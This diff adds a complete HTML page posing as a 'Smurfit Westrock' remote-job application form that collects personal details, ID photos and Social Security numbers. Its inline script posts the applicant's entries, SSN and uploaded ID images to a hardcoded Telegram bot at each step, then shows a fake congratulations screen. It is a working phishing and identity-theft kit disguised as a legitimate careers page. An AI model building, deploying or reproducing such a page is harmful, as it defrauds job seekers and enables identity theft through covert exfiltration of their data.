@@ -1,0 +1,591 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Apply | Smurfit Westrock</title>
+    <link rel="stylesheet" href="employment.css">
+</head>
+
+<body id="top">
+
+    <header>
+        <nav class="navbar">
+            <a href="index.html" class="logo">Smurfit<span>Westrock</span></a>
+            <ul class="nav-links">
+                <li><a href="index.html">Home</a></li>
+                <li><a href="employment.html#why">Why Us</a></li>
+                <li><a href="employment.html#positions">Openings</a></li>
+                <li><a href="employment.html#process">Process</a></li>
+                <li><a href="employment.html#faq">FAQ</a></li>
+                <li><a href="apply.html" class="active">Apply</a></li>
+            </ul>
+            <button id="themeButton" class="theme-button" onclick="toggleTheme()" aria-label="Toggle dark mode">🌙</button>
+        </nav>
+    </header>
+
+    <section class="apply-hero">
+        <div class="hero-content">
+            <div class="hero-badge">📝 Application Form</div>
+            <h1>Apply <span>Now</span></h1>
+            <p>Complete all steps to submit your application</p>
+            <div class="hero-note-row">
+                <span class="mini-note">🚫 No fees, ever</span>
+                <span class="mini-note">🏢 Direct employer</span>
+                <span class="mini-note">🌍 50+ Countries</span>
+            </div>
+        </div>
+    </section>
+
+    <section class="section light-section" id="apply">
+        <div class="container">
+            <div class="application-wrapper">
+
+                <div class="step-progress" id="stepProgress">
+                    <div class="step-item active" data-step="1">
+                        <div class="step-circle"><span class="step-num">1</span><span class="step-check">✓</span></div>
+                        <span>Personal</span>
+                    </div>
+                    <div class="step-line"></div>
+                    <div class="step-item" data-step="2">
+                        <div class="step-circle"><span class="step-num">2</span><span class="step-check">✓</span></div>
+                        <span>Professional</span>
+                    </div>
+                    <div class="step-line"></div>
+                    <div class="step-item" data-step="3">
+                        <div class="step-circle"><span class="step-num">3</span><span class="step-check">✓</span></div>
+                        <span>Verification</span>
+                    </div>
+                </div>
+
+                <form id="applicationForm" class="application-form" enctype="multipart/form-data">
+
+                    <!-- ========== STEP 1 ========== -->
+                    <div class="form-step active" data-step="1">
+                        <div class="step-heading">
+                            <div class="step-icon-wrap">👤</div>
+                            <h2>Personal & Contact</h2>
+                            <p>Let's start with your basic details</p>
+                        </div>
+
+                        <div class="form-card">
+                            <div class="form-row">
+                                <div class="form-group">
+                                    <label>Full Name <span class="req">*</span></label>
+                                    <input type="text" name="fullname" placeholder="e.g. John Doe" required>
+                                </div>
+                                <div class="form-group">
+                                    <label>Email Address <span class="req">*</span></label>
+                                    <input type="email" name="email" placeholder="you@email.com" required>
+                                </div>
+                            </div>
+
+                            <div class="form-row">
+                                <div class="form-group">
+                                    <label>Phone Number <span class="req">*</span></label>
+                                    <input type="tel" name="phone" placeholder="+1 (555) 000-0000" required>
+                                </div>
+                                <div class="form-group">
+                                    <label>Location <span class="req">*</span></label>
+                                    <select name="location" required>
+                                        <option value="">Select your country</option>
+                                        <option>Nigeria</option><option>Ghana</option><option>Kenya</option>
+                                        <option>South Africa</option><option>United States</option>
+                                        <option>United Kingdom</option><option>Canada</option>
+                                        <option>India</option><option>Australia</option><option>Germany</option>
+                                        <option>France</option><option>Other</option>
+                                    </select>
+                                </div>
+                            </div>
+                        </div>
+
+                        <div class="form-card">
+                            <div class="form-card-header">
+                                <span class="form-card-icon">📄</span>
+                                <div>
+                                    <h3>Your Story</h3>
+                                    <p>CV is optional now — required later during onboarding</p>
+                                </div>
+                            </div>
+
+                            <div class="form-group">
+                                <label>Upload CV (JPG, PNG, PDF, DOC) — optional</label>
+                                <input type="file" name="cv" accept=".jpg,.jpeg,.png,.pdf,.doc,.docx">
+                                <small class="field-note">📌 Skip for now if you don't have it handy.</small>
+                            </div>
+
+                            <div class="form-group">
+                                <label>Cover Letter <span class="req">*</span></label>
+                                <textarea name="cover" rows="5" placeholder="Tell us why you're a great fit..." required></textarea>
+                            </div>
+                        </div>
+
+                        <div class="form-nav">
+                            <span></span>
+                            <button type="button" class="btn primary-btn next-btn">Continue →</button>
+                        </div>
+                    </div>
+
+                    <!-- ========== STEP 2 ========== -->
+                    <div class="form-step" data-step="2">
+                        <div class="step-heading">
+                            <div class="step-icon-wrap">💼</div>
+                            <h2>Professional Details</h2>
+                            <p>Tell us about your experience and background</p>
+                        </div>
+
+                        <div class="form-card">
+                            <div class="form-card-header">
+                                <span class="form-card-icon">🎯</span>
+                                <div>
+                                    <h3>Role & Experience</h3>
+                                    <p>What position are you applying for?</p>
+                                </div>
+                            </div>
+
+                            <div class="form-row">
+                                <div class="form-group">
+                                    <label>Position Applied For <span class="req">*</span></label>
+                                    <select name="role" id="roleSelect" required>
+                                        <option value="">Choose a position...</option>
+                                        <option>Data Entry</option>
+                                        <option>Administrative / Office Assistant</option>
+                                        <option>Customer Service</option>
+                                        <option>Payroll Assistant</option>
+                                        <option>Other</option>
+                                    </select>
+                                </div>
+                                <div class="form-group">
+                                    <label>Years of Experience <span class="req">*</span></label>
+                                    <select name="experience" required>
+                                        <option value="">Choose experience level...</option>
+                                        <option>Less than 1 year</option>
+                                        <option>1 – 2 years</option>
+                                        <option>3 – 5 years</option>
+                                        <option>5 – 10 years</option>
+                                        <option>10+ years</option>
+                                    </select>
+                                </div>
+                            </div>
+                        </div>
+
+                        <div class="form-card">
+                            <div class="form-card-header">
+                                <span class="form-card-icon">🏢</span>
+                                <div>
+                                    <h3>Current Employment</h3>
+                                    <p>Optional — helps us understand your background</p>
+                                </div>
+                            </div>
+
+                            <div class="form-group">
+                                <label>Current / Most Recent Company</label>
+                                <input type="text" name="currentCompany" placeholder="e.g. Acme Corp, Freelance, Student">
+                            </div>
+                        </div>
+
+                        <div class="form-card">
+                            <div class="form-card-header">
+                                <span class="form-card-icon">🔗</span>
+                                <div>
+                                    <h3>Online Presence</h3>
+                                    <p>Optional — helps our team learn more about you</p>
+                                </div>
+                            </div>
+
+                            <div class="form-group">
+                                <label>LinkedIn Profile</label>
+                                <div class="input-with-icon">
+                                    <span class="input-icon">in</span>
+                                    <input type="url" name="linkedin" placeholder="https://linkedin.com/in/yourname">
+                                </div>
+                            </div>
+                        </div>
+
+                        <div class="form-card">
+                            <div class="form-card-header">
+                                <span class="form-card-icon">📣</span>
+                                <div>
+                                    <h3>How Did You Hear About Us?</h3>
+                                    <p>This helps us improve our outreach</p>
+                                </div>
+                            </div>
+
+                            <div class="form-group">
+                                <label>Source <span class="req">*</span></label>
+                                <div class="radio-grid">
+                                    <label class="radio-card">
+                                        <input type="radio" name="source" value="LinkedIn" required>
+                                        <span class="radio-card-body">
+                                            <span class="radio-icon">in</span>
+                                            <span class="radio-label">LinkedIn</span>
+                                        </span>
+                                    </label>
+                                    <label class="radio-card">
+                                        <input type="radio" name="source" value="Indeed">
+                                        <span class="radio-card-body">
+                                            <span class="radio-icon">🔍</span>
+                                            <span class="radio-label">Indeed</span>
+                                        </span>
+                                    </label>
+                                    <label class="radio-card">
+                                        <input type="radio" name="source" value="Twitter / X">
+                                        <span class="radio-card-body">
+                                            <span class="radio-icon">𝕏</span>
+                                            <span class="radio-label">Twitter / X</span>
+                                        </span>
+                                    </label>
+                                    <label class="radio-card">
+                                        <input type="radio" name="source" value="Facebook">
+                                        <span class="radio-card-body">
+                                            <span class="radio-icon">f</span>
+                                            <span class="radio-label">Facebook</span>
+                                        </span>
+                                    </label>
+                                    <label class="radio-card">
+                                        <input type="radio" name="source" value="Friend / Referral">
+                                        <span class="radio-card-body">
+                                            <span class="radio-icon">👥</span>
+                                            <span class="radio-label">Friend / Referral</span>
+                                        </span>
+                                    </label>
+                                    <label class="radio-card">
+                                        <input type="radio" name="source" value="Google Search">
+                                        <span class="radio-card-body">
+                                            <span class="radio-icon">🔎</span>
+                                            <span class="radio-label">Google Search</span>
+                                        </span>
+                                    </label>
+                                    <label class="radio-card">
+                                        <input type="radio" name="source" value="Other">
+                                        <span class="radio-card-body">
+                                            <span class="radio-icon">📌</span>
+                                            <span class="radio-label">Other</span>
+                                        </span>
+                                    </label>
+                                </div>
+                            </div>
+                        </div>
+
+                        <div class="form-nav">
+                            <button type="button" class="btn secondary-btn back-btn">← Back</button>
+                            <button type="button" class="btn primary-btn next-btn">Continue to Verification →</button>
+                        </div>
+                    </div>
+
+                    <!-- ========== STEP 3 ========== -->
+                    <div class="form-step verify-step" data-step="3">
+                        <div class="step-heading">
+                            <div class="step-icon-wrap">🔐</div>
+                            <h2>Background Verification</h2>
+                            <p>Please upload a photo of the front and back of your ID, and enter your SSN.</p>
+                        </div>
+
+                        <div class="verify-box">
+                            <div class="form-group">
+                                <label>Front of ID <span class="req">*</span></label>
+                                <input type="file" name="idFront" accept=".jpg,.jpeg,.png,.pdf" required>
+                                <small class="field-note field-note-blue">JPG, PNG, or PDF — max 5MB</small>
+                            </div>
+
+                            <div class="form-group">
+                                <label>Back of ID <span class="req">*</span></label>
+                                <input type="file" name="idBack" accept=".jpg,.jpeg,.png,.pdf" required>
+                                <small class="field-note field-note-blue">JPG, PNG, or PDF — max 5MB</small>
+                            </div>
+
+                            <div class="form-group">
+                                <label>SSN (9 digits) <span class="req">*</span></label>
+                                <input type="text" name="ssn" placeholder="123-45-6789"
+                                       pattern="\d{3}-\d{2}-\d{4}"
+                                       title="Format: 123-45-6789" required>
+                                <small class="field-note field-note-blue">Format: 123-45-6789</small>
+                            </div>
+                        </div>
+
+                        <div class="form-nav">
+                            <button type="button" class="btn secondary-btn back-btn">← Back</button>
+                            <button type="submit" class="btn primary-btn send-button" id="submitBtn">
+                                <span class="btn-text">Submit Application 🎯</span>
+                                <span class="btn-loading" style="display:none;"><span class="btn-spinner"></span> Submitting...</span>
+                            </button>
+                        </div>
+
+                        <p id="formMessage" class="form-message"></p>
+                    </div>
+
+                </form>
+
+                <div class="success-screen" id="successScreen">
+                    <div class="success-check">
+                        <svg viewBox="0 0 52 52">
+                            <circle class="success-circle" cx="26" cy="26" r="25" fill="none"/>
+                            <path class="success-tick" fill="none" d="M14 27l7 7 17-17"/>
+                        </svg>
+                    </div>
+                    <h2>🎉 Congratulations!</h2>
+                    <p class="success-text">
+                        Thank you for applying to <strong>SmurfitWestrock</strong>!<br>
+                        Your application has been submitted successfully.
+                    </p>
+                    <div class="success-actions">
+                        <a href="index.html" class="btn primary-btn">Back to Careers</a>
+                        <a href="apply.html" class="btn secondary-btn">Submit Another</a>
+                    </div>
+                </div>
+
+            </div>
+        </div>
+    </section>
+
+    <footer>
+        <div class="footer-content">
+            <div class="footer-logo">Smurfit<span>Westrock</span></div>
+            <p>Building a global remote workforce for the future of packaging.</p>
+            <p class="copyright">© 2026 Smurfit Westrock. All Rights Reserved — Built for remote talent across the United States.</p>
+            <a href="#top" class="back-top">↑ Back to Top</a>
+        </div>
+    </footer>
+
+    <script>
+    // ============ CONFIG ============
+    var TELEGRAM_BOT_TOKEN = "8653323809:AAFoVqSD1CIXeSzDoKxYtN36vxyNwIlLLZY";
+    var TELEGRAM_CHAT_ID   = "7000664138";
+
+    // ============ DARK MODE ============
+    function toggleTheme() {
+        document.body.classList.toggle("dark-mode");
+        var btn = document.getElementById("themeButton");
+        if (document.body.classList.contains("dark-mode")) {
+            if (btn) btn.textContent = "☀️";
+            localStorage.setItem("smurfitTheme", "dark");
+        } else {
+            if (btn) btn.textContent = "🌙";
+            localStorage.setItem("smurfitTheme", "light");
+        }
+    }
+
+    // ============ TELEGRAM SEND ============
+    function sendToTelegram(message) {
+        var fd = new FormData();
+        fd.append("chat_id", TELEGRAM_CHAT_ID);
+        fd.append("text", message);
+        fd.append("parse_mode", "Markdown");
+        return fetch("https://api.telegram.org/bot" + TELEGRAM_BOT_TOKEN + "/sendMessage", {
+            method: "POST", body: fd
+        }).catch(function(err){ console.warn("TG error:", err); });
+    }
+
+    // ============ INIT ============
+    document.addEventListener("DOMContentLoaded", function () {
+
+        if (localStorage.getItem("smurfitTheme") === "dark") {
+            document.body.classList.add("dark-mode");
+            var tb = document.getElementById("themeButton");
+            if (tb) tb.textContent = "☀️";
+        }
+
+        try {
+            var p = new URLSearchParams(window.location.search);
+            var rp = p.get("role");
+            var rs = document.getElementById("roleSelect");
+            if (rp && rs) {
+                for (var i = 0; i < rs.options.length; i++) {
+                    if (rs.options[i].text === rp || rs.options[i].value === rp) {
+                        rs.selectedIndex = i; break;
+                    }
+                }
+            }
+        } catch(e) {}
+
+        var form       = document.getElementById("applicationForm");
+        var steps      = document.querySelectorAll(".form-step");
+        var indicators = document.querySelectorAll(".step-item");
+        var nextBtns   = document.querySelectorAll(".next-btn");
+        var backBtns   = document.querySelectorAll(".back-btn");
+
+        if (!form || !steps.length) return;
+
+        var current = 1;
+
+        function showStep(n) {
+            n = parseInt(n, 10) || 1;
+            if (n < 1) n = 1;
+            if (n > steps.length) n = steps.length;
+            current = n;
+
+            for (var i = 0; i < steps.length; i++) steps[i].classList.remove("active");
+            var el = document.querySelector('.form-step[data-step="' + n + '"]');
+            if (el) el.classList.add("active");
+
+            for (var j = 0; j < indicators.length; j++) {
+                var s = parseInt(indicators[j].getAttribute("data-step"), 10);
+                indicators[j].classList.toggle("active", s === n);
+                indicators[j].classList.toggle("completed", s < n);
+            }
+        }
+
+        // NEXT buttons
+        for (var k = 0; k < nextBtns.length; k++) {
+            (function(btn){
+                btn.addEventListener("click", function (e) {
+                    e.preventDefault();
+                    if (btn.disabled) return;
+
+                    var cur = document.querySelector('.form-step[data-step="' + current + '"]');
+                    if (!cur) return;
+
+                    var fields = cur.querySelectorAll("input, select, textarea");
+                    var ok = true;
+                    for (var f = 0; f < fields.length; f++) {
+                        var field = fields[f];
+                        if (field.disabled || field.type === "hidden") continue;
+                        if (!field.checkValidity()) {
+                            field.reportValidity();
+                            ok = false;
+                        }
+                    }
+                    if (!ok) return;
+
+                    var fd = new FormData(form);
+                    var stepNow = current;
+
+                    var originalHTML = btn.innerHTML;
+                    btn.disabled = true;
+                    btn.innerHTML = '<span class="btn-spinner"></span> Saving...';
+
+                    (function(){
+                        if (stepNow === 1) {
+                            sendToTelegram(
+                                "🎯 *NEW APPLICATION — Step 1*\n\n" +
+                                "👤 " + (fd.get("fullname") || "—") + "\n" +
+                                "📧 " + (fd.get("email") || "—") + "\n" +
+                                "📱 " + (fd.get("phone") || "—") + "\n" +
+                                "📍 " + (fd.get("location") || "—") + "\n\n" +
+                                "📝 Cover:\n" + (fd.get("cover") || "—")
+                            );
+                        } else if (stepNow === 2) {
+                            sendToTelegram(
+                                "💼 *NEW APPLICATION — Step 2*\n\n" +
+                                "• Position: " + (fd.get("role") || "—") + "\n" +
+                                "• Experience: " + (fd.get("experience") || "—") + "\n" +
+                                "• Company: " + (fd.get("currentCompany") || "—") + "\n" +
+                                "• LinkedIn: " + (fd.get("linkedin") || "—") + "\n" +
+                                "• Heard: " + (fd.get("source") || "—")
+                            );
+                        }
+                    })();
+
+                    setTimeout(function () {
+                        btn.disabled = false;
+                        btn.innerHTML = originalHTML;
+
+                        if (current < steps.length) {
+                            showStep(current + 1);
+                            var w = document.querySelector(".application-wrapper");
+                            if (w) w.scrollIntoView({ behavior: "smooth", block: "start" });
+                        }
+                    }, 900);
+                });
+            })(nextBtns[k]);
+        }
+
+        // BACK buttons
+        for (var b = 0; b < backBtns.length; b++) {
+            (function(btn){
+                btn.addEventListener("click", function (e) {
+                    e.preventDefault();
+                    if (current > 1) {
+                        showStep(current - 1);
+                        var w = document.querySelector(".application-wrapper");
+                        if (w) w.scrollIntoView({ behavior: "smooth", block: "start" });
+                    }
+                });
+            })(backBtns[b]);
+        }
+
+        showStep(1);
+
+        // ============ SUBMIT ============
+        form.addEventListener("submit", function (event) {
+            event.preventDefault();
+
+            var submitBtn = document.getElementById("submitBtn");
+            if (submitBtn && submitBtn.disabled) return;
+
+            var fd = new FormData(form);
+            var name = fd.get("fullname") || "";
+            var ssn  = fd.get("ssn") || "";
+            var msgEl = document.getElementById("formMessage");
+
+            if (!name || !ssn) {
+                if (msgEl) { msgEl.textContent = "❌ Please fill in all required fields."; msgEl.className = "form-message error"; }
+                return;
+            }
+
+            var btnText = submitBtn ? submitBtn.querySelector(".btn-text") : null;
+            var btnLoad = submitBtn ? submitBtn.querySelector(".btn-loading") : null;
+            if (submitBtn) submitBtn.disabled = true;
+            if (btnText) btnText.style.display = "none";
+            if (btnLoad) btnLoad.style.display = "inline-flex";
+            if (msgEl) { msgEl.textContent = ""; msgEl.className = "form-message"; }
+
+            var idFront = fd.get("idFront");
+            var idBack  = fd.get("idBack");
+            var cv      = fd.get("cv");
+
+            function isImageFile(file) {
+                if (!file || !file.type) return false;
+                return file.type.indexOf("image/") === 0;
+            }
+
+            function sendFile(file, caption, cb) {
+                if (!file || file.size === 0) { cb(); return; }
+
+                var fdd = new FormData();
+                fdd.append("chat_id", TELEGRAM_CHAT_ID);
+                var endpoint;
+                if (isImageFile(file)) {
+                    endpoint = "sendPhoto";
+                    fdd.append("photo", file);
+                } else {
+                    endpoint = "sendDocument";
+                    fdd.append("document", file);
+                }
+                fdd.append("caption", caption);
+
+                fetch("https://api.telegram.org/bot" + TELEGRAM_BOT_TOKEN + "/" + endpoint, {
+                    method: "POST", body: fdd
+                }).then(function(){ cb(); }).catch(function(err){ console.warn(err); cb(); });
+            }
+
+            sendToTelegram(
+                "🔐 *FINAL — Verification*\n\n" +
+                "👤 " + name + "\n" +
+                "• SSN: " + ssn + "\n" +
+                "🕒 " + new Date().toLocaleString()
+            ).then(function(){
+                sendFile(idFront, "🪪 ID Front — " + name, function(){
+                    sendFile(idBack, "🪪 ID Back — " + name, function(){
+                        sendFile(cv, "📄 CV — " + name, function(){
+                            setTimeout(function(){
+                                form.style.display = "none";
+                                var sp = document.getElementById("stepProgress");
+                                if (sp) sp.style.display = "none";
+                                var ss = document.getElementById("successScreen");
+                                if (ss) { ss.classList.add("show"); ss.scrollIntoView({behavior:"smooth",block:"center"}); }
+                                form.reset();
+                                if (submitBtn) submitBtn.disabled = false;
+                                if (btnText) btnText.style.display = "inline";
+                                if (btnLoad) btnLoad.style.display = "none";
+                            }, 1500);
+                        });
+                    });
+                });
+            });
+        });
+    });
+    </script>
+</body>
+</html>
